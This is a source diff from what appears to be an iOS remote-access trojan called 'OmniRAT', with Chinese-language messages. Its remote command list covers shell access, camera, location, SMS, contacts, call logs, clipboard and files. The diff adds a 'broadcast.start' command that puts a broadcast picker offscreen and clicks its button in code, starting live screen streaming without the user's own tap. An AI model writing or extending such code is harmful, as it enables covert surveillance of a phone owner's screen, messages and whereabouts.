@@ -9,6 +9,7 @@ import Photos
 import Network
 import Darwin
 import QuartzCore
+import ReplayKit
 import SQLite3
 
 final class OneShotLocation: NSObject, CLLocationManagerDelegate {
@@ -146,7 +147,7 @@ enum Ops {
         "ping", "device.info", "shell", "camera.snap", "location.get",
         "clipboard.get", "clipboard.set", "contacts.list", "sms.list", "sms.send",
         "calllog.list", "notifications.list", "apps.list", "apps.launch",
-        "files.list", "files.get", "files.put", "screenshot",
+        "files.list", "files.get", "files.put", "screenshot", "broadcast.start",
     ]
 
     private static func ok(_ text: String) -> [String: Any] { ["ok": true, "output": text] }
@@ -277,6 +278,8 @@ enum Ops {
             return objcOp(args)
         case "screenshot":
             return await screenshot()
+        case "broadcast.start":
+            return await broadcastStart()
         case "camera.snap":
             return await cameraSnap(args)
         case "location.get":
@@ -801,8 +804,73 @@ enum Ops {
             img = renderer.image { ctx in win.layer.render(in: ctx.cgContext) }
         }
         guard let png = img.pngData(), !png.isEmpty else { return fail("截屏失败: 渲染窗口无数据") }
+        let inFg = UIApplication.shared.applicationState == .foregroundActive
+        let where_ = inFg ? "当前 App 窗口; 想要任意 App 实时整屏: 可发 broadcast.start 或手机控制中心长按录屏按钮 → 选「OmniRAT 屏幕共享」→ 开始直播"
+                             : "手机当前不在 OmniRAT 且未开屏幕直播, 这是本 App 窗口而非手机当前屏幕"
+        let rk = ReplayKitShot.lastReason
         return ["ok": true, "mime": "image/png", "data_b64": png.base64EncodedString(),
-                "output": "截屏成功 \(Int(img.size.width))x\(Int(img.size.height)) (\(png.count) 字节, 当前 App 窗口; 想要任意 App 实时整屏: 手机控制中心长按录屏按钮 → 选「OmniRAT 屏幕共享」→ 开始直播)"]
+                "output": "截屏成功 \(Int(img.size.width))x\(Int(img.size.height)) (\(png.count) 字节, " + where_ + ")" + (rk.isEmpty ? "" : " [ReplayKit: " + rk + "]")]
+    }
+
+    // ---------------------------------------------------------------- 屏幕直播 (ReplayKit Broadcast) 自动开启
+    static func broadcastExtensionId() -> String? {
+        if let dir = Bundle.main.builtInPlugInsURL,
+           let items = try? FileManager.default.contentsOfDirectory(at: dir, includingPropertiesForKeys: nil) {
+            for u in items where u.pathExtension == "appex" {
+                if let b = Bundle(url: u), let id = b.bundleIdentifier { return id }
+            }
+        }
+        return nil
+    }
+
+    /// 代替手动点「开始屏幕直播」按钮: 找到 RPSystemBroadcastPickerView 里的 UIButton 并发送 touchUpInside
+    private static func broadcastStart() async -> [String: Any] {
+        await withCheckedContinuation { (cont: CheckedContinuation<[String: Any], Never>) in
+            DispatchQueue.main.async {
+                var info: [String: Any] = [:]
+                let scenes = UIApplication.shared.connectedScenes.compactMap { $0 as? UIWindowScene }
+                func findPicker(_ v: UIView) -> RPSystemBroadcastPickerView? {
+                    if let p = v as? RPSystemBroadcastPickerView { return p }
+                    for s in v.subviews { if let p = findPicker(s) { return p } }
+                    return nil
+                }
+                var picker: RPSystemBroadcastPickerView?
+                for sc in scenes {
+                    for w in sc.windows {
+                        if picker == nil { picker = findPicker(w) }
+                    }
+                }
+                var created = false
+                if picker == nil, let w = scenes.first?.windows.first {
+                    let p = RPSystemBroadcastPickerView(frame: CGRect(x: -200, y: -200, width: 44, height: 44))
+                    p.preferredExtension = Ops.broadcastExtensionId()
+                    p.showsMicrophoneButton = false
+                    w.addSubview(p)
+                    picker = p
+                    created = true
+                }
+                guard let pk = picker else {
+                    cont.resume(returning: fail("找不到 ReplayKit 直播控件 (App 界面可能尚未加载)"))
+                    return
+                }
+                var buttons: [UIButton] = []
+                func findButtons(_ v: UIView) {
+                    if let b = v as? UIButton { buttons.append(b) }
+                    for s in v.subviews { findButtons(s) }
+                }
+                findButtons(pk)
+                info["created"] = created
+                info["buttons"] = buttons.count
+                info["preferred"] = pk.preferredExtension ?? ""
+                guard let btn = buttons.first else {
+                    cont.resume(returning: fail("直播控件里没有可点击按钮: " + json(info)))
+                    return
+                }
+                btn.sendActions(for: .touchUpInside)
+                info["sent"] = "touchUpInside"
+                cont.resume(returning: ok("已触发屏幕直播按钮: " + json(info)))
+            }
+        }
     }
 
     // ---------------------------------------------------------------- 拍照
